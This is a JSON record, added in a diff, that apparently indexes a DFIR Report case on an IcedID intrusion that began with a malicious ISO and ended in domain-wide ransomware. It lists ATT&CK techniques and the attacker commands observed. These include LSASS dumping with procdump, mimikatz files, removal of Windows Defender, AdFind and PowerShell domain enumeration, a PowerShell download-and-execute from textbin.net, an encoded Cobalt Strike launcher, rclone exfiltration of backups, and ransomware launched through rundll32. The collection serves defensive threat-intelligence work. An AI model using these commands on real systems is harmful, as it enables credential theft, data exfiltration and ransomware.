@@ -1,0 +1,470 @@
+{
+ "id": "2023-04-03-dfir-report-malicious-iso-file-leads-to-domain-wide-ransomware",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Malicious ISO File Leads to Domain Wide Ransomware",
+ "url": "https://thedfirreport.com/2023/04/03/malicious-iso-file-leads-to-domain-wide-ransomware/",
+ "published": "2023-04-03",
+ "summary": "IcedID continues to deliver malspam emails to facilitate a compromise. This case covers the activity from a campaign in late September of 2022. Post exploitation activities detail some familiar and some new techniques and tooling, which led to domain wide ransomware. This case shares similarities of the IcedID campaign detailed by Malware-Traffic-Analysis.net, where the ADGet.exe […]",
+ "techniques": [
+  "T1033",
+  "T1566.001",
+  "T1047",
+  "T1059.003",
+  "T1204.002",
+  "T1086",
+  "T1035",
+  "T1053.005",
+  "T1068",
+  "T1134",
+  "T1218.010",
+  "T1218.011",
+  "T1003.006",
+  "T1003.001",
+  "T1482",
+  "T1082",
+  "T1018",
+  "T1615",
+  "T1614.001",
+  "T1124",
+  "T1135",
+  "T1087.002",
+  "T1083",
+  "T1021.001",
+  "T1021.002",
+  "T1570",
+  "T1021.006",
+  "T1074.001",
+  "T1071.001",
+  "T1567.002",
+  "T1486",
+  "T1531",
+  "T1562.001",
+  "T1553.005"
+ ],
+ "cves": [
+  "CVE-2020-1472"
+ ],
+ "queries": [
+  {
+   "language": "KQL",
+   "title": "Windows Security Logs discovery",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /c D:\\max\\eyewear.bat",
+   "program": "cmd.exe",
+   "section": "Malicious ISO file"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "xcopy /s /i /e /h max\\easygoing.dat C:\\Users\\[REDACTED]\\AppData\\Local\\Temp\\*",
+   "program": "xcopy.exe",
+   "truncated": true,
+   "section": "Malicious ISO file"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32 C:\\Users\\[REDACTED]\\AppData\\Local\\Temp\\easygoing.dat,#1",
+   "program": "rundll32.exe",
+   "truncated": true,
+   "section": "Malicious ISO file"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\svchost.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32.exe \"C:\\Users\\[REDACTED]\\AppData\\Local\\[REDACTED]\\[REDACTED]\\Utucka.dll\",#1 --oxoj=\"CategoryBeyond\\license.dat\"",
+   "program": "rundll32.exe",
+   "truncated": true,
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c echo nbproc > \\\\.\\pipe\\nbproc",
+   "program": "cmd.exe",
+   "section": "Named pipe impersonation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c echo xgxfpw > \\\\.\\pipe\\xgxfpw",
+   "program": "cmd.exe",
+   "section": "Named pipe impersonation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c echo ylfdup > \\\\.\\pipe\\ylfdup",
+   "program": "cmd.exe",
+   "section": "Named pipe impersonation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe Uninstall-WindowsFeature -Name Windows-Defender-GUI",
+   "program": "powershell.exe",
+   "section": "Windows Defender tampering"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\RuntimeBroker.exe",
+   "section": "Process injection"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\syswow64\\rundll32.exe",
+   "section": "Process injection"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\mimikatz.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\mimikatz.exe.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\mimikatz_cryptovanniy.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\ProgramData\\notepad.exe\" \"C:\\ProgramData\\katz.ps1",
+   "program": "notepad.exe",
+   "truncated": true,
+   "section": "Credential Access"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\rundll32.exe",
+   "section": "Code injection in LSASS"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "c:\\windows\\temp\\procdump64.exe -accepteula -ma lsass.exe fwtsqmfile00.dmp",
+   "program": "procdump64.exe",
+   "section": "Code injection in LSASS"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts /all_trusts",
+   "program": "nltest.exe",
+   "section": "Classic ransomware discovery stages"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view /all /domain",
+   "program": "net.exe",
+   "section": "Classic ransomware discovery stages"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net config workstation",
+   "program": "net.exe",
+   "section": "Classic ransomware discovery stages"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Users\\[REDACTED]\\AppData\\Local\\Temp\\Nigu.exe",
+   "truncated": true,
+   "section": "Classic ransomware discovery stages"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C net group \"domain admins\" /domain",
+   "program": "cmd.exe",
+   "section": "Classic ransomware discovery stages"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C net group \"enterprise admins\" /domain",
+   "program": "cmd.exe",
+   "section": "Classic ransomware discovery stages"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C net user [REDACTED] /domain",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Classic ransomware discovery stages"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C echo %%temp%%",
+   "program": "cmd.exe",
+   "section": "Classic ransomware discovery stages"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C nslookup hostname",
+   "program": "cmd.exe",
+   "section": "Classic ransomware discovery stages"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C powershell.exe Add-WindowsCapability --online --Name \"Rsat.ActiveDirectory.DS-LDS.Tools~~~~0.0.1.0\"",
+   "program": "cmd.exe",
+   "section": "RSAT installation to enumerate domain computers properties"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C powershell.exe Import-Module ActiveDirectory",
+   "program": "cmd.exe",
+   "section": "RSAT installation to enumerate domain computers properties"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C powershell.exe Get-Help Export-CSV",
+   "program": "cmd.exe",
+   "section": "RSAT installation to enumerate domain computers properties"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C powershell.exe Get-Help Get-ADComputer",
+   "program": "cmd.exe",
+   "section": "RSAT installation to enumerate domain computers properties"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C powershell.exe Get-ADComputer -Filter * -Properties * | Export-CSV \"C:\\ProgramData\\ADComputers.csv\" -NoTypeInformation",
+   "program": "cmd.exe",
+   "section": "RSAT installation to enumerate domain computers properties"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C powershell.exe Get-ADComputer -Filter * -Properties * | Export-CSV -Path \"C:\\ProgramData\\ADComputers.csv\" -NoTypeInformation",
+   "program": "cmd.exe",
+   "section": "RSAT installation to enumerate domain computers properties"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C powershell.exe Get-ADComputer -Identity [REDACTED] -Properties *",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "RSAT installation to enumerate domain computers properties"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C powershell.exe get-ADcomputer -Filter * | Where-Object {$a=$_.name; $_.DistinguishedName -ne \"CN=$a,OU=[REDACTED],DC=[REDACTED],DC=[REDACTED]\"} | Sort-Object name | Select-Object name | Export-csv C:\\ProgramData\\ADComputers.csv -NoTypeInformation",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "RSAT installation to enumerate domain computers properties"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C dir /s *file/ Microsoft.ActiveDirectory.Management.dll",
+   "program": "cmd.exe",
+   "section": "RSAT installation to enumerate domain computers properties"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C where /r C:\\Windows\\WinSxS\\ *Microsoft.ActiveDirectory.Management.dll*",
+   "program": "cmd.exe",
+   "section": "RSAT installation to enumerate domain computers properties"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C nslook up [REDACTED]",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Hands on keyboard!"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C nslookup USERFirstName UserLastName",
+   "program": "cmd.exe",
+   "section": "Hands on keyboard!"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group administartors /domain",
+   "program": "net.exe",
+   "section": "Hands on keyboard!"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C net ttime",
+   "program": "cmd.exe",
+   "section": "Hands on keyboard!"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f (objectcategory=person) > ad_users.txt",
+   "program": "adfind.exe",
+   "section": "AdFind"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f objectcategory=computer > ad_computers.txt",
+   "program": "adfind.exe",
+   "section": "AdFind"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f objectcategory=computer -csv name operatingSystem > ad_computers_enum.txt",
+   "program": "adfind.exe",
+   "section": "AdFind"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f (objectcategory=organizationalUnit) > ad_ous.txt",
+   "program": "adfind.exe",
+   "section": "AdFind"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -subnets -f (objectCategory=subnet) > ad_subnets.txt",
+   "program": "adfind.exe",
+   "section": "AdFind"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"(objectcategory=group)\" > ad_group.txt",
+   "program": "adfind.exe",
+   "section": "AdFind"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -gcb -sc trustdmp > ad_trustdmp.txt",
+   "program": "adfind.exe",
+   "section": "AdFind"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic /node:<REDACTED> /user:\"<REDACTED>\" /password:\"<REDACTED>\" logicaldisk get caption,description,drivetype,providername,volumename",
+   "program": "wmic.exe",
+   "truncated": true,
+   "section": "WMIC"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\lsass.exe",
+   "section": "Remote Desktop Protocol"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\system32\\NOTEPAD.EXE\" C:\\Users\\REDACTED\\Downloads\\pon.txt",
+   "program": "notepad.exe",
+   "section": "Remote Desktop Protocol"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell iex((new-object net.webclient).downloadstring('https://textbin.net/raw/ls1jhefawt'))",
+   "program": "powershell.exe",
+   "section": "Remote Desktop Protocol"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\cmd.exe",
+   "section": "Collection"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -np -w hidden -encodedcommand JABzAD0ATgBlAHcAL [.....] --> CS beacon",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Remote Access Software"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\windows\\syswow64\\windowspowershell\\v1.0\\powershell.exe",
+   "section": "Remote Access Software"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C cmd.exe /c",
+   "program": "cmd.exe",
+   "section": "Remote Access Software"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\anydesk.exe",
+   "section": "Remote Access Software"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rclone.exe copy --max-age 5y \"\\\\[REDACTED BACKUP]\\E:\\[REDACTED]\\\" remote:Groups --exclude \"*.{psd,7z,dwg,rar,MTS,MOV,pst,PRF,mp3,skp,tmp,gcp,zip,ZIP,MP4,tiff,ava4,psb,tif,DNG,AVI,FIT,FIL,mp4,dxf,mov,rcs,mdb,iso,json,man,exe,gz,ISO,dll,BAK,bak,tib,MP3,tar,m4v,vmdk,vm,PBD,db,BAKDB,icon,msi,ai,gif,cab,iso,png,eps,lib,avi,msg,crs,LIB,CRS,mpg,dcm,tif}\" -q --ignore-existing --auto-confirm --multi-thread-streams 12 --transfers 12 -P",
+   "program": "rclone.exe",
+   "truncated": true,
+   "section": "Rclone"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32 locker_32.dll,run /target=@2.txt",
+   "program": "rundll32.exe",
+   "section": "Ransomware"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"c:\\windows\\syswow64\\windowspowershell\\v1.0\\powershell.exe\" -Version 5.1 -s -NoLogo -NoProfile",
+   "program": "powershell.exe",
+   "section": "Ransomware"
+  }
+ ]
+}
